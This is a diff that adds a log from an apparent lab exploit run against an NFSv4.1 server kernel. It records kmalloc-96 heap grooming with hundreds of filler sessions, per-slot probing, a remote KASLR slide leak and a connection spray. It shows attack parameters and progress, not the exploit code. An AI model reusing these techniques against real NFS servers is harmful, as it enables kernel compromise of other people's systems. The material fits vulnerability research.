@@ -1,0 +1,60 @@
+[shim] zf_exploit3 wire parsers replaced with big-endian versions (chain2.d32 is LE); kernel-struct reads keep d32
+   0.08s [*] tf2_endgame2 host=10.0.3.50:2049 mode=endgame kc=False boot=final_2 jsonl=/home/lab/nfs2root/experiments/tf2_final_2.jsonl retries=1
+   0.08s [J] {"boot": "final_2", "gids": 0, "host": "tf2m", "kind": "mark_cred", "mode": "endgame", "t": 0.083, "uid": "0xffffffff"}
+   0.08s [J] {"anchor": "0x60", "attempt": 0, "boot": "final_2", "cmd": "/srv/nfs/shared/x", "fill": 512, "guard": true, "host": "10.0.3.50", "kc": false, "kind": "env", "mode": "endgame", "page_offset_base": null, "port": 2049, "proof": "/srv/nfs/shared/p", "retries": 1, "sac": true, "slide_truth": null, "t": 0.085, "text": null, "vmemmap_base": null}
+   0.09s    0.0s [P0] clientid=76fd0b6b56486526 carrier=76fd0b6b564865260100000000000000 cached=100 maxreqs=4 RECLAIM_COMPLETE=0 fh=01000701e905020000000000f8e0ee1594e18f650000000000000000ea050200b20f816c -- OPEN is gated on the grace period and retried after the hunts
+   0.23s    0.2s [F] kmalloc-96 fill: 512 x 42-slot session(s) in 0.15s (512 filler session(s) live) -- before the remote slide phase
+   0.24s [J] {"boot": "final_2", "kind": "slide_warm", "mode": "endgame", "prime": false, "seconds": 0.01, "sessions": 48, "t": 0.24}
+   0.30s [J] {"boot": "final_2", "k": -1, "kind": "s1_filler", "made": 96, "mode": "endgame", "t": 0.298, "total": 96}
+   0.30s    0.2s [D] mark w=0 -> succ 40 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.31s    0.2s [D] mark w=1 -> succ 25 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.31s    0.2s [D] mark w=2 -> succ 4 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.31s    0.2s [D] mark w=3 -> succ 0 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.32s    0.2s [D] mark w=4 -> succ 21 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.32s    0.2s [D] mark w=5 -> succ 7 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.33s    0.2s [D] mark w=6 -> succ 10 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.33s    0.3s [D] mark w=7 -> succ 22 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.34s    0.3s [D] mark w=8 -> succ 15 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.34s    0.3s [D] mark w=9 -> succ 41 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.34s    0.3s [D] mark w=10 -> succ 24 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.35s    0.3s [D] mark w=11 -> succ 18 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.35s    0.3s [D] mark w=12 -> succ 28 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.35s    0.3s [D] mark w=13 -> succ 32 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.36s    0.3s [D] mark w=14 -> succ 6 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.36s    0.3s [D] mark w=15 -> succ 33 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.36s    0.3s [D] mark w=16 -> succ 31 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.37s    0.3s [D] mark w=17 -> succ 11 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.37s    0.3s [D] mark w=18 -> succ 3 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.38s    0.3s [D] mark w=19 -> succ 14 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.38s    0.3s [D] mark w=20 -> succ 27 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.39s    0.3s [D] w=21: no slot of this session answered 10076: the 0xF60 writer or a foreign successor -- no store ever (status=10067/REP_TOO_BIG_TO_CACHE hits=[])
+   0.40s    0.3s [D] mark w=22 -> succ 9 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.40s    0.3s [D] mark w=23 -> succ 39 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.40s    0.3s [D] mark w=24 -> succ 35 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.41s    0.3s [D] mark w=25 -> succ 26 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.41s    0.3s [D] mark w=26 -> succ 5 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.42s    0.3s [D] mark w=27 -> succ 36 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.42s    0.3s [D] mark w=28 -> succ 20 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.42s    0.3s [D] mark w=29 -> succ 13 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.43s    0.3s [D] mark w=30 -> succ 19 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.43s    0.4s [D] mark w=31 -> succ 2 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.43s    0.4s [D] mark w=32 -> succ 12 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.44s    0.4s [D] mark w=33 -> succ 17 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.44s    0.4s [D] mark w=34 -> succ 30 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.44s    0.4s [D] mark w=35 -> succ 8 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.45s    0.4s [D] mark w=36 -> succ 38 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.45s    0.4s [D] mark w=37 -> succ 16 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.45s    0.4s [D] mark w=38 -> succ 34 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.45s    0.4s [D] mark w=39 -> succ 37 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.46s    0.4s [D] mark w=40 -> succ 23 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.46s    0.4s [D] mark w=41 -> succ 29 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.47s [J] {"boot": "final_2", "dst": 40, "kind": "map_disarm", "mode": "endgame", "src": 0, "status": 0, "t": 0.467}
+   0.47s [J] {"anchor_idx": 40, "anchor_off": "0xc60", "boot": "final_2", "complete": true, "kind": "wire_map", "mapped": 42, "mode": "endgame", "records": 8, "t": 0.468, "why": "ok"}
+   0.72s [J] {"accept": true, "anchor": "0xf60", "boot": "final_2", "hits": 12, "kind": "slide_window", "mode": "endgame", "page1_bytes": 89, "reason": "accepted", "second": 0, "slide": "0x400000", "t": 0.723, "truth": null, "words": 12}
+   0.72s [J] {"boot": "final_2", "conns": 96, "info": {"accepts": 1, "windows": ["0xf60"]}, "k": -1, "kc_p1": null, "kind": "slide_victim", "mapped": 42, "mode": "endgame", "pairs": 41, "rounds": 1, "sid": "76fd0b6b564865263402000000000000", "slide": "0x400000", "t": 0.723}
+   0.72s [S] remote slide 0x400000 from victim -1 (96 conns, 1 round(s))
+   0.73s [J] {"accept": true, "boot": "final_2", "kind": "slide_warmup", "mode": "endgame", "t": 0.734, "u": 0}
+   0.74s [J] {"boot": "final_2", "info": {"accepts": 1, "windows": ["0xf60"]}, "kind": "slide_remote", "mode": "endgame", "slide": "0x400000", "t": 0.735, "truth": null}
+   0.75s [J] {"boot": "final_2", "kind": "spray", "made": 64, "mode": "endgame", "n": 64, "sid": "76fd0b6b564865263702000000000000", "socks": 64, "t": 0.753}
+   0.75s [S] conn spray: 64/64 conn(s) bound after CREATE_SESSION
+Connection to 127.0.0.1 closed by remote host.
